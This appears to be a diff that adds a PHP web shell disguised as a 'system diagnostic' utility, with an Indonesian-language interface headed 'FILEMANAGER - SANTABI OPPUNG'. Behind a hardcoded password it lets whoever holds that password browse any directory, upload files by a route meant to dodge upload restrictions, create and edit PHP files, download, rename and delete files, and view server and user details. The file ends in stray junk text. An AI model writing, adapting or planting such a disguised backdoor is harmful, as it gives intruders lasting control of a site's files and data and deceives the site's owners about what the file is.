@@ -1,0 +1,938 @@
+<?php
+/**
+ * Application Resource Utility & Diagnostic Tool
+ * Recommended filename: system-diagnostic.php
+ */
+
+session_start();
+
+// Konfigurasi Keamanan (Ganti password Anda di sini)
+define('SYS_PASS', 'admin123');
+
+// Sesi Autentikasi
+if (isset($_POST['sys_auth_submit'])) {
+    if ($_POST['sys_pass'] === SYS_PASS) {
+        $_SESSION['sys_logged'] = true;
+    }
+    header("Location: " . $_SERVER['PHP_SELF']);
+    exit;
+}
+
+if (isset($_GET['sys_logout'])) {
+    session_destroy();
+    header("Location: " . $_SERVER['PHP_SELF']);
+    exit;
+}
+
+if (!isset($_SESSION['sys_logged']) || $_SESSION['sys_logged'] !== true) {
+    ?>
+    <!DOCTYPE html>
+    <html lang="id">
+    <head>
+        <meta charset="UTF-8">
+        <title>System Authentication</title>
+        <style>
+    .box {
+    position: absolute;
+    top: 50%;
+    left: 50%;
+    transform: translate(-50%, -50%);
+}
+body {
+    background: linear-gradient(135deg, #0f172a, #1e3a8a);
+    color: #ffffff;
+    font-family: "Segoe UI", Arial, sans-serif;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    min-height: 100vh;
+    margin: 0;
+}
+
+.box {
+    background: #ffffff;
+    padding: 35px;
+    border-radius: 16px;
+    border: 1px solid #dce3eb;
+    width: 320px;
+    box-shadow: 0 15px 40px rgba(0,0,0,0.25);
+}
+
+.box h3 {
+    color: #1e3a8a !important;
+    font-size: 24px;
+}
+
+input {
+    width: 100%;
+    padding: 12px;
+    margin: 12px 0;
+    background: #f8fafc;
+    border: 1px solid #cbd5e1;
+    color: #1e293b;
+    border-radius: 8px;
+    box-sizing: border-box;
+}
+
+input:focus {
+    outline: 2px solid #60a5fa;
+    border-color: #2563eb;
+}
+
+button {
+    width: 100%;
+    padding: 12px;
+    background: #2563eb;
+    color: #ffffff;
+    border: none;
+    border-radius: 8px;
+    cursor: pointer;
+    font-weight: bold;
+}
+
+button:hover {
+    background: #1d4ed8;
+}
+        </style>
+    </head>
+    <body>
+        <div class="box">
+            <h3 style="margin-top:0; color:#60a5fa; text-align:center;">GAS CONG</h3>
+            <form method="POST">
+                <input type="password" name="sys_pass" placeholder="Enter password..." required autofocus>
+                <button type="submit" name="sys_auth_submit">CUCUK SINI</button>
+            </form>
+        </div>
+    </body>
+    </html>
+    <?php
+    exit;
+}
+
+// Manajemen Direktori
+$targetDir = $_GET['dir'] ?? __DIR__;
+$currentPath = realpath($targetDir) ?: __DIR__;
+$currentPath = str_replace('\\', '/', $currentPath);
+
+// Eksekusi Perintah (POST Handlers)
+if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+    $action = $_POST['sys_action'] ?? '';
+
+    // Upload via file_put_contents (Aman dari pembatasan move_uploaded_file)
+    if ($action === 'upload' && isset($_FILES['sys_file'])) {
+        $fileInfo = $_FILES['sys_file'];
+        if ($fileInfo['error'] === UPLOAD_ERR_OK) {
+            $destination = $currentPath . '/' . basename($fileInfo['name']);
+            $fileData = @file_get_contents($fileInfo['tmp_name']);
+            if ($fileData !== false) {
+                @file_put_contents($destination, $fileData);
+            }
+        }
+    } 
+    // Buat Folder Baru
+    elseif ($action === 'mkdir' && !empty($_POST['folder_name'])) {
+        $newDir = $currentPath . '/' . trim($_POST['folder_name']);
+        if (!file_exists($newDir)) {
+            @mkdir($newDir, 0755, true);
+        }
+    } 
+    // Buat File Baru
+    elseif ($action === 'mkfile' && !empty($_POST['file_name'])) {
+        $newFile = $currentPath . '/' . trim($_POST['file_name']);
+        if (!file_exists($newFile)) {
+            @file_put_contents($newFile, '');
+        }
+    } 
+    // Hapus File / Folder
+    elseif ($action === 'delete' && !empty($_POST['target_item'])) {
+        $targetItem = $currentPath . '/' . $_POST['target_item'];
+        if (file_exists($targetItem)) {
+            if (is_dir($targetItem)) {
+                @rmdir($targetItem);
+            } else {
+                @unlink($targetItem);
+            }
+        }
+    } 
+    // Simpan Perubahan Edit File
+    elseif ($action === 'save_edit' && isset($_POST['file_name'], $_POST['file_content'])) {
+        $targetFile = $currentPath . '/' . $_POST['file_name'];
+        if (is_file($targetFile)) {
+            @file_put_contents($targetFile, $_POST['file_content']);
+        }
+    }
+
+
+    // Rename File / Folder
+    elseif ($action === 'rename' && isset($_POST['old_name'], $_POST['new_name'])) {
+        $oldName = trim($_POST['old_name']);
+        $newName = trim($_POST['new_name']);
+
+        if (
+            $oldName !== '' &&
+            $newName !== '' &&
+            $oldName !== '.' &&
+            $oldName !== '..' &&
+            $newName !== '.' &&
+            $newName !== '..' &&
+            basename($oldName) === $oldName &&
+            basename($newName) === $newName &&
+            strpos($newName, '/') === false &&
+            strpos($newName, '\\') === false
+        ) {
+            $oldPath = $currentPath . '/' . $oldName;
+            $newPath = $currentPath . '/' . $newName;
+
+            if (is_link($oldPath)) {
+                $_SESSION['sys_notice'] = 'Rename symbolic link tidak diizinkan!';
+            } elseif (!file_exists($oldPath)) {
+                $_SESSION['sys_notice'] = 'File atau folder tidak ditemukan!';
+            } elseif (file_exists($newPath)) {
+                $_SESSION['sys_notice'] = 'Nama baru sudah digunakan!';
+            } elseif (@rename($oldPath, $newPath)) {
+                $_SESSION['sys_notice'] = 'Berhasil mengganti nama menjadi ' . $newName;
+            } else {
+                $_SESSION['sys_notice'] = 'Gagal mengganti nama!';
+            }
+        } else {
+            $_SESSION['sys_notice'] = 'Nama baru tidak valid!';
+        }
+    }
+
+
+    header("Location: ?dir=" . urlencode($currentPath));
+    exit;
+}
+
+// Handler Unduh Berkas
+if (isset($_GET['download'])) {
+    $downloadFile = realpath($currentPath . '/' . $_GET['download']);
+    if ($downloadFile && is_file($downloadFile)) {
+        header('Content-Type: application/octet-stream');
+        header('Content-Disposition: attachment; filename="' . basename($downloadFile) . '"');
+        header('Content-Length: ' . filesize($downloadFile));
+        @readfile($downloadFile);
+        exit;
+    }
+}
+
+// Mode Edit Berkas
+$editFile = $_GET['edit'] ?? null;
+$editContent = ($editFile && is_file($currentPath . '/' . $editFile)) ? @file_get_contents($currentPath . '/' . $editFile) : null;
+
+// Scan Direktori (Silent & Aman)
+$scanResult = @scandir($currentPath) ?: [];
+$directoryItems = array_diff($scanResult, ['.', '..']);
+
+$serverName = $_SERVER['SERVER_SOFTWARE'] ?? 'Unknown';
+$systemInfo = php_uname('s') . ' ' . php_uname('r') . ' ' . php_uname('m');
+$phpVersion = PHP_VERSION;
+$scriptOwner = get_current_user();
+
+$freeBytes = @disk_free_space($currentPath);
+
+$freeSpace = ($freeBytes !== false)
+    ? number_format($freeBytes / 1024 / 1024 / 1024, 2) . ' GB'
+    : 'Unavailable';
+
+?>
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <title>System Diagnostic & Resource Utility</title>
+    
+<style>
+
+    .page-header {
+    background: linear-gradient(135deg, #34495e, #3498db);
+    color: #fff;
+    text-align: center;
+    padding: 30px 20px;
+    border-radius: 15px 15px 0 0;
+    margin-bottom: 0;
+}
+
+.page-header h1 {
+    font-size: 40px;
+    margin: 0 0 15px;
+    font-weight: 700;
+}
+
+.page-header p {
+    font-size: 20px;
+    margin: 0;
+    color: #fff;
+}
+
+    .action-buttons {
+    display: flex;
+    align-items: center;
+    gap: 7px;
+    flex-wrap: wrap;
+}
+
+.action-btn {
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    gap: 5px;
+
+    padding: 6px 12px;
+    border: none;
+    border-radius: 6px;
+
+    font-size: 14px;
+    font-weight: 500;
+    text-decoration: none;
+    white-space: nowrap;
+    cursor: pointer;
+}
+
+/* Download - Cyan */
+.btn-download {
+    background: #17a2b8;
+    color: #fff;
+}
+
+/* Edit - Ungu */
+.btn-edit {
+    background: #7040c6;
+    color: #fff;
+}
+
+/* Rename - Kuning */
+.btn-rename {
+    background: #ffbd08;
+    color: #222;
+}
+
+/* Delete - Merah */
+.btn-delete {
+    background: #dc3545;
+    color: #fff;
+}
+
+.action-btn:hover {
+    opacity: 0.85;
+    text-decoration: none;
+}
+
+
+/* Layout sidebar dan daftar file */
+.workspace {
+    display: grid;
+    grid-template-columns: 280px minmax(0, 1fr);
+    gap: 0;
+    align-items: stretch;
+    background: #ffffff;
+    border-top: 1px solid #dce3eb;
+}
+
+/* Sidebar Server Information */
+.server-sidebar {
+    background: #f8f9fa;
+    border-right: 1px solid #dce3eb;
+    padding: 20px;
+    min-width: 0;
+}
+
+.server-sidebar h3 {
+    color: #34495e;
+    font-size: 20px;
+    margin: 0 0 16px;
+}
+
+.server-card {
+    background: #ffffff;
+    border-left: 5px solid #3498db;
+    border-radius: 8px;
+    padding: 14px;
+    margin-bottom: 12px;
+    box-shadow: 0 2px 8px rgba(44, 62, 80, 0.06);
+    overflow-wrap: anywhere;
+}
+
+.server-card strong {
+    color: #34495e;
+    display: block;
+    margin-bottom: 3px;
+}
+
+.server-card span {
+    color: #718096;
+    display: block;
+}
+
+/* Area utama daftar file */
+.file-main {
+    padding: 20px;
+    min-width: 0;
+    overflow-x: auto;
+    background: #ffffff;
+}
+
+/* Responsive untuk layar kecil */
+@media (max-width: 850px) {
+    .workspace {
+        grid-template-columns: 1fr;
+    }
+
+    .server-sidebar {
+        border-right: none;
+        border-bottom: 1px solid #dce3eb;
+    }
+
+    .file-main {
+        padding: 12px;
+    }
+}
+
+
+
+/* Ubah input di panel Upload / Folder / File menjadi biru */
+.container > .panel:nth-of-type(2) input[type="text"],
+.container > .panel:nth-of-type(2) input[type="file"] {
+    background: #2c3e50 !important;
+    color: #ffffff !important;
+    border: 1px solid #5ca9e6 !important;
+}
+
+/* Placeholder input */
+.container > .panel:nth-of-type(2) input[type="text"]::placeholder {
+    color: #dceeff !important;
+}
+
+/* Tombol Choose File */
+.container > .panel:nth-of-type(2) input[type="file"]::file-selector-button {
+    background: #3498db;
+    color: #ffffff;
+    border: none;
+    padding: 6px 10px;
+    border-radius: 4px;
+    cursor: pointer;
+}
+
+/* Area input saat dipilih */
+.container > .panel:nth-of-type(2) input:focus {
+    outline: 2px solid #80caff;
+    outline-offset: 1px;
+}
+
+
+/* Active Path - panel pertama */
+.container > .panel:nth-of-type(1) {
+    background: linear-gradient(
+        110deg,
+        #2c3e50 0%,
+        #3498db 100%
+    ) !important;
+
+    border: 1px solid #3498db !important;
+    color: #ffffff !important;
+}
+
+/* Tulisan Active Path */
+.container > .panel:nth-of-type(1) strong,
+.container > .panel:nth-of-type(1) span {
+    color: #ffffff !important;
+}
+/* Header File Manager */
+.page-header {
+    background: linear-gradient(
+        110deg,
+        #2c3e50 0%,
+        #3498db 100%
+    );
+    color: #ffffff;
+    text-align: center;
+    padding: 30px 20px;
+    border-radius: 15px 15px 0 0;
+    margin-bottom: 0;
+}
+
+.page-header h1 {
+    font-size: 40px;
+    margin: 0 0 15px;
+}
+
+.page-header p {
+    font-size: 20px;
+    margin: 0;
+}
+
+/* Panel Upload, Folder, dan File - panel kedua */
+.container > .panel:nth-of-type(2) {
+    background: linear-gradient(
+        110deg,
+        #2c3e50 0%,
+        #3498db 100%
+    ) !important;
+
+    border: 1px solid #3498db !important;
+}
+
+/* Input tetap putih agar mudah dibaca */
+.container > .panel:nth-of-type(2) input {
+    background: #ffffff !important;
+    color: #2c3e50 !important;
+    border: 1px solid #ced4da !important;
+}
+
+/* Placeholder input */
+.container > .panel:nth-of-type(2) input::placeholder {
+    color: #8492a6 !important;
+}
+
+    :root {
+        --bg-start: #667eea;
+        --bg-end: #764ba2;
+
+        --primary: #3498db;
+        --primary-dark: #2c3e50;
+
+        --surface: #ffffff;
+        --surface-soft: #f8f9fa;
+        --sidebar: #e9ecef;
+
+        --text: #2c3e50;
+        --text-muted: #718096;
+
+        --border: #dce3eb;
+
+        --green: #28a745;
+        --green-hover: #218838;
+
+        --cyan: #17a2b8;
+        --cyan-hover: #138496;
+
+        --purple: #6f42c1;
+        --purple-hover: #59359a;
+
+        --yellow: #ffc107;
+        --yellow-hover: #e0a800;
+
+        --red: #dc3545;
+        --red-hover: #c82333;
+    }
+
+    body {
+        background: linear-gradient(
+            135deg,
+            var(--bg-start),
+            var(--bg-end)
+        );
+        color: var(--text);
+        font-family: "Segoe UI", Arial, sans-serif;
+        padding: 20px;
+        margin: 0;
+        font-size: 14px;
+        line-height: 1.6;
+        min-height: 100vh;
+    }
+
+    a {
+        color: #007bff;
+        text-decoration: none;
+    }
+
+    a:hover {
+        color: #0056b3;
+        text-decoration: underline;
+    }
+
+    .container {
+    width: 80%;
+    max-width: 1600px;
+    margin: 20px auto;
+    box-sizing: border-box;
+    }
+
+    .panel {
+        background: var(--surface-soft);
+        border: 1px solid var(--border);
+        padding: 18px;
+        border-radius: 10px;
+        margin-bottom: 15px;
+
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+        flex-wrap: wrap;
+        gap: 10px;
+    }
+
+    table {
+        width: 100%;
+        border-collapse: collapse;
+        background: var(--surface);
+        border: 1px solid var(--border);
+        border-radius: 8px;
+        overflow: hidden;
+    }
+
+    th, td {
+        padding: 12px 15px;
+        text-align: left;
+        border-bottom: 1px solid var(--border);
+    }
+
+    th {
+        background: #f1f5f9;
+        color: #34495e;
+        font-weight: 600;
+    }
+
+    td {
+        color: var(--text);
+    }
+
+    tr:hover {
+        background: #f5f9ff;
+    }
+
+    input[type="text"],
+    input[type="file"] {
+        background: #ffffff;
+        color: var(--text);
+        border: 1px solid #ced4da;
+        padding: 9px 12px;
+        border-radius: 6px;
+        font-family: inherit;
+        font-size: 13px;
+        outline: none;
+        box-sizing: border-box;
+    }
+
+    input[type="text"]:focus,
+    input[type="file"]:focus {
+        border-color: #80bdff;
+        box-shadow: 0 0 0 3px rgba(0, 123, 255, 0.15);
+    }
+
+    button {
+        background: var(--primary);
+        color: #ffffff;
+        border: none;
+        padding: 8px 13px;
+        border-radius: 6px;
+        cursor: pointer;
+        font-family: inherit;
+        font-size: 13px;
+        font-weight: 600;
+        transition: background 0.2s ease;
+    }
+
+    button:hover {
+        background: #217dbb;
+    }
+
+    .btn-danger {
+        background: var(--red);
+    }
+
+    .btn-danger:hover {
+        background: var(--red-hover);
+    }
+
+    .btn-warning {
+        background: var(--yellow);
+        color: #212529;
+    }
+
+    .btn-warning:hover {
+        background: var(--yellow-hover);
+    }
+
+    .btn-success {
+        background: var(--green);
+    }
+
+    .btn-success:hover {
+        background: var(--green-hover);
+    }
+
+    .btn-download {
+        background: var(--cyan);
+    }
+
+    .btn-download:hover {
+        background: var(--cyan-hover);
+    }
+
+    .btn-edit {
+        background: var(--purple);
+    }
+
+    .btn-edit:hover {
+        background: var(--purple-hover);
+    }
+
+    textarea {
+        width: 100%;
+        height: 400px;
+        background: #ffffff;
+        color: #2c3e50;
+        border: 1px solid #ced4da;
+        padding: 14px;
+        font-family: Consolas, "Courier New", monospace;
+        font-size: 13px;
+        line-height: 1.6;
+        border-radius: 8px;
+        box-sizing: border-box;
+        resize: vertical;
+        outline: none;
+    }
+
+    textarea:focus {
+        border-color: #80bdff;
+        box-shadow: 0 0 0 3px rgba(0, 123, 255, 0.12);
+    }
+
+    ::placeholder {
+        color: #9aa5b1;
+    }
+
+    @media (max-width: 600px) {
+        body {
+            padding: 10px;
+        }
+
+        .panel {
+            padding: 12px;
+        }
+
+        th, td {
+            padding: 10px;
+        }
+    }
+    /* Warna tulisan nama file dan folder */
+td a,
+td a:visited {
+    color: #111111;
+}
+
+/* Warna saat mouse diarahkan */
+td a:hover {
+    color: #333333;
+    text-decoration: underline;
+}
+
+</style>
+
+
+</head>
+<body>
+    <div class="container">
+        <!-- Header File Manager -->
+<div class="page-header">
+    <h1>📁 FILEMANAGER - SANTABI OPPUNG</h1>
+    <p>PUSHH TERUSS SAMPE PECAH PECAH ANCOR </p>
+</div>
+
+<!-- Top Navigation Panel -->
+<div class="panel">
+    <div>
+    <strong>Active Path:</strong>
+
+    <?php
+    $pathParts = explode('/', rtrim($currentPath, '/'));
+    $breadcrumbPath = '';
+
+    foreach ($pathParts as $i => $part):
+
+        if ($i === 0 && preg_match('/^[A-Za-z]:$/', $part)) {
+            $breadcrumbPath = $part . '/';
+        } else {
+            $breadcrumbPath = rtrim($breadcrumbPath, '/') . '/' . $part;
+        }
+    ?>
+
+        <a href="?dir=<?= urlencode($breadcrumbPath) ?>"
+           style="color:#60a5fa;text-decoration:none;">
+            <?= htmlspecialchars($part) ?>
+        </a>
+
+        <?php if ($i < count($pathParts) - 1): ?>
+            <span style="color:white;"> / </span>
+        <?php endif; ?>
+
+    <?php endforeach; ?>
+</div>
+
+    <div>
+        <a href="?sys_logout=1"
+           style="color: #f87171; font-weight: bold;">
+            [ Logout ]
+        </a>
+    </div>
+</div>
+
+        <!-- Action Forms Panel -->
+        <div class="panel">
+            <form method="POST" enctype="multipart/form-data" style="display: flex; gap: 5px; align-items: center;">
+                <input type="hidden" name="sys_action" value="upload">
+                <input type="file" name="sys_file" required>
+                <button type="submit">Upload</button>
+            </form>
+            <form method="POST" style="display: flex; gap: 5px;">
+                <input type="hidden" name="sys_action" value="mkdir">
+                <input type="text" name="folder_name" placeholder="Folder Name" required>
+                <button type="submit" class="btn-warning">+ Folder</button>
+            </form>
+            <form method="POST" style="display: flex; gap: 5px;">
+                <input type="hidden" name="sys_action" value="mkfile">
+                <input type="text" name="file_name" placeholder="Filename.php" required>
+                <button type="submit" class="btn-success">+ File</button>
+            </form>
+        </div>
+
+        <!-- Editor View or Directory Table View -->
+
+<div class="workspace">
+
+    <aside class="server-sidebar">
+
+        <h3>📊 Server Information</h3>
+
+        <div class="server-card">
+            <strong>Server:</strong>
+            <span><?= htmlspecialchars($serverName) ?></span>
+        </div>
+
+        <div class="server-card">
+            <strong>System:</strong>
+            <span><?= htmlspecialchars($systemInfo) ?></span>
+        </div>
+
+        <div class="server-card">
+            <strong>PHP Version:</strong>
+            <span><?= htmlspecialchars($phpVersion) ?></span>
+        </div>
+
+        <div class="server-card">
+            <strong>User:</strong>
+            <span><?= htmlspecialchars($scriptOwner) ?></span>
+        </div>
+
+        <div class="server-card">
+            <strong>Directory:</strong>
+            <span><?= htmlspecialchars($currentPath) ?></span>
+        </div>
+
+        <div class="server-card">
+            <strong>Free Space:</strong>
+            <span><?= htmlspecialchars($freeSpace) ?></span>
+        </div>
+
+    </aside>
+
+    <main class="file-main">
+
+
+<?php if (isset($_GET['rename'])): ?>
+    <div class="panel" style="display:block;">
+        <h3 style="color:#60a5fa;">Rename File / Folder</h3>
+
+        <form method="POST" style="display:flex; gap:8px; flex-wrap:wrap;">
+            <input type="hidden" name="sys_action" value="rename">
+
+            <input
+                type="hidden"
+                name="old_name"
+                value="<?= htmlspecialchars(basename($_GET['rename']), ENT_QUOTES, 'UTF-8') ?>"
+            >
+
+            <input
+                type="text"
+                name="new_name"
+                value="<?= htmlspecialchars(basename($_GET['rename']), ENT_QUOTES, 'UTF-8') ?>"
+                placeholder="Nama baru"
+                required
+            >
+
+            <button type="submit" class="btn-success">Simpan Rename</button>
+
+            <a href="?dir=<?= urlencode($currentPath) ?>"
+               style="padding:6px 12px; background:#f6f2f2; color:white; border-radius:4px;">
+                Batal
+            </a>
+        </form>
+    </div>
+<?php endif; ?>
+
+<?php if (isset($_SESSION['sys_notice'])): ?>
+    <div class="panel">
+        <?= htmlspecialchars($_SESSION['sys_notice'], ENT_QUOTES, 'UTF-8') ?>
+    </div>
+    <?php unset($_SESSION['sys_notice']); ?>
+<?php endif; ?>
+
+        <?php if ($editContent !== null): ?>
+            <div class="panel" style="display: block;">
+                <h3 style="margin-top: 0; color: #60a5fa;">Editing: <?= htmlspecialchars($editFile) ?></h3>
+                <form method="POST">
+                    <input type="hidden" name="sys_action" value="save_edit">
+                    <input type="hidden" name="file_name" value="<?= htmlspecialchars($editFile) ?>">
+                    <textarea name="file_content"><?= htmlspecialchars($editContent) ?></textarea>
+                    <div style="margin-top: 10px; display: flex; gap: 10px;">
+                        <button type="submit">Save Changes</button>
+                        <a href="?dir=<?= urlencode($currentPath) ?>" style="padding: 6px 12px; background: #f6f2f2; color: #fff; border-radius: 4px; text-decoration: none;">Cancel</a>
+                    </div>
+                </form>
+            </div>
+        <?php else: ?>
+            <table>
+                <thead>
+                    <tr>
+                        <th>Item Name</th>
+                        <th>Size</th>
+                        <th>Last Modified</th>
+                        <th style="text-align: right;">Actions</th>
+                    </tr>
+                </thead>
+                <tbody>
+                    <?php 
+                    $parentDir = dirname($currentPath);
+                    if ($parentDir !== $currentPath): 
+                    ?>
+                    <?php endif; ?>
+
+                    <?php foreach ($directoryItems as $item): 
+                        $fullItemPath = $currentPath . '/' . $item;
+                        $isDirectory = is_dir($fullItemPath);
+                    ?>
+                    <tr>
+                        <td>
+                            <?= $isDirectory ? '📁' : '📄' ?>
+                            <?php if ($isDirectory): ?>
+                                <a href="?dir=<?= urlencode($fullItemPath) ?>"><?= htmlspecialchars($item) ?></a>
+                            <?php else: ?>
+                                <?= htmlspecialchars($item) ?>
+                            <?php endif; ?>
+                        </td>
+                        <td><?= $isDirectory ? '-' : number_format(@filesize($fullItemPath)) . ' B' ?></td>
+                        <td><?= @date("Y-m-d H:i:s", @filemtime($fullItemPath)) ?></td>
+                        <td style="text-align: right;">
+                            <a href="?dir=<?= urlencode($currentPath) ?>&rename=<?= urlencode($item) ?>"class="action-btn btn-rename">🔄 Rename</a>
+                            <?php if (!$isDirectory): ?>
+                            <a href="?dir=<?= urlencode($currentPath) ?>&edit=<?= urlencode($item) ?>"class="action-btn btn-edit">✏️ Edit</a>
+                            <a href="?dir=<?= urlencode($currentPath) ?>&download=<?= urlencode($item) ?>"class="action-btn btn-download"> 📥 Download</a>
+                            <?php endif; ?>
+                            <form method="POST" style="display:inline;" onsubmit="return confirm('Confirm deletion of <?= htmlspecialchars($item) ?>?')">
+                                <input type="hidden" name="sys_action" value="delete">
+                                <input type="hidden" name="target_item" value="<?= htmlspecialchars($item) ?>">
+                                <button type="submit" class="action-btn btn-delete">🗑️ Delete</button>
+                            </form>
+                        </td>
+                    </tr>
+                    <?php endforeach; ?>
+                </tbody>
+            </table>
+        <?php endif; ?>
+    </div>
+    </main>
+</div>
+</body>
+</html>
+sadsadsadssadsadsad
